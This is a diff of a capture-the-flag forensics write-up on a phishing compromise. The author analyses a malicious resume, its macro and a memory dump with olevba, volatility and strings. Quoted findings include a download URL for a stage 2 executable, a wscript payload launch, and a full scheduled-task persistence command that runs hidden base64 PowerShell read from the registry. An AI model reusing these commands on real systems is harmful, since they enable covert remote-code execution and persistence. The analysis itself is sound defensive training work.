@@ -4,8 +4,8 @@
 
 Set up your virtual environment
 To successfully complete this room, you'll need to set up your virtual environment. This involves starting the Lab Machine, ensuring you're equipped with the necessary tools and access to tackle the challenges ahead.
+
 Lab machineMachine info
-Status:Off
 Start Lab Machine
 
 After having a severe attack from the Boogeyman, Quick Logistics LLC improved its security defences. However, the Boogeyman returns with new and improved tactics, techniques and procedures. 
@@ -76,7 +76,6 @@ Spear Phishing Human Resources
 
 Maxine, a Human Resource Specialist working for Quick Logistics LLC, received an application from one of the open positions in the company. Unbeknownst to her, the attached resume was malicious and compromised her workstation.
 
-
 The security team was able to flag some suspicious commands executed on the workstation of Maxine, which prompted the investigation. Given this, you are tasked to analyse and assess the impact of the compromise.
 
 
@@ -96,9 +95,7 @@ I used grep to find `@` symbol in the `.eml` file ad this revealed the answers f
 ```
 
 
-
 2. What is the email of the victim employee?
-
 
 
 3. What is the name of the attached malicious document?
@@ -109,7 +106,6 @@ I again used grep to find the name of the attachment.
   I have attached my resume to this email for your review.
   <div class=3D"ContentPasted0">I have attached my resume to this email for y=
   Content-Disposition: attachment; filename="Resume_WesleyTaylor.doc"; size=64000;
-
 
 
 4. What is the MD5 hash of the malicious attachment?
@@ -143,14 +139,15 @@ To get the MD5 hash of the malicious, I had to extract it from the raw memory im
 
 Now that I have dumpred the malicious file, I ran `md5sum` against the file.
 
+```
   griptape@thm:~/.../Artefacts$ md5sum Resume_WesleyTaylor.doc 
   xxxxxxxxxxxxxxxb95804352ebec6c5b  Resume_WesleyTaylor.doc
-
+```
 
 
 5. What URL is used to download the stage 2 payload based on the document's macro?
 
-Using the hint from above, I used `olvba` to get the URL for the payload.
+Using the hint from above, I used `olevba` to get the URL for the payload.
 
 ```
   griptape@thm:~/.../Artefacts$ olevba Resume_WesleyTaylor.doc 
@@ -215,18 +212,15 @@ Using the hint from above, I used `olvba` to get the URL for the payload.
 ```
 
 
-
 6. What is the name of the process that executed the newly downloaded stage 2 payload?
 
 The name of the process and the file path of the payload is in the `olevba` output.
 
+```
   shell_object.Exec ("wscript.exe C:\ProgramData\update.js")
-
-
-
+```
 
 7. What is the full file path of the malicious stage 2 payload?
-
 
 
 8. What is the PID of the process that executed the stage 2 payload?
@@ -240,7 +234,6 @@ Using `volatility` with the `psscan` plugin, I could `grep` the output for `wcri
 
 
 9. What is the parent PID of the process that executed the stage 2 payload?
-
 
 
 10. What URL is used to download the malicious binary executed by the stage 2 payload?
@@ -258,7 +251,6 @@ Knowing the URL from the `olevba` output, I ran `strings` against the memory dum
   var url = "https://files.boogeymanisback.lol/aa2a9c53cbb80416d3b47d85538d9971/update.exe"
 ```
 
-
 11. What is the PID of the malicious process used to establish the C2 connection?
 
 I used the `PsTree` plugin  and grepped for the PID 4260, this gave me the answer to this and the next question.
@@ -269,10 +261,7 @@ I used the `PsTree` plugin  and grepped for the PID 4260, this gave me the answe
   ****** 6216 4260  updater.exe 0xe58f87ac0080  18  - 3 False 2023-08-21 14:12:48.000000 UTC  N/A \Device\HarddiskVolume2\Windows\Tasks\updater.exe "C:\Windows\Tasks\updater.exe"  C:\Windows\Tasks\updater.exe
 ```
 
-
 12. What is the full file path of the malicious process used to establish the C2 connection?
-
-
 
 
 13. What is the IP address and port of the C2 connection initiated by the malicious binary? (Format: IP address:port)
@@ -328,12 +317,9 @@ Strings and grep came in clutch again for the next 2 questions.
   Resume_WesleyTaylor (002)
 ```
 
-
 15. The attacker implanted a scheduled task right after establishing the c2 callback. What is the full command used by the attacker to maintain persistent access?
 
 ```
   griptape@thm:~/.../Artefacts$ strings WKSTN-2961.raw | grep "schtasks /Create"
   BkAGUAcgBzAC4AQQBkAGQAKAAiAEMAbwBvAGsAaQBlACIALAAiAGgAbABGAEsAcwBBAE8AagA9AFkAYgBNAEwANwAxAGsAUgBtAEsAZQBBADUAMAAzAE0AOABWAGoAcwA4AFcAOABXADQAZgBZAD0AIgApADsAJABkAGEAdABhAD0AJAB3AGMALgBEAG8AdwBuAGwAbwBhAGQARABhAHQAYQAoACQAcwBlAHIAKwAkAHQAKQA7ACQAaQB2AD0AJABkAGEAdABhAFsAMAAuAC4AMwBdADsAJABkAGEAdABhAD0AJABkAGEAdABhAFsANAAuAC4AJABkAGEAdABhAC4AbABlAG4AZwB0AGgAXQA7AC0AagBvAGkAbgBbAEMAaABhAHIAWwBdAF0AKAAmACAAJABSACAAJABkAGEAdABhACAAKAAkAEkAVgArACQASwApACkAfABJAEUAWAA=;schtasks /Create /F /SC DAILY /ST 09:00 /TN Updater /TR 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe -NonI -W hidden -c \"IEX ([Text.Encoding]::UNICODE.GetString([Convert]::FromBase64String((gp HKCU:\Software\Microsoft\Windows\CurrentVersion debug).debug)))\"';'Schtasks persistence established using listener http stored in HKCU:\Software\Microsoft\Windows\CurrentVersion\debug with Updater daily trigger at 09:00.'
 ```
-
-
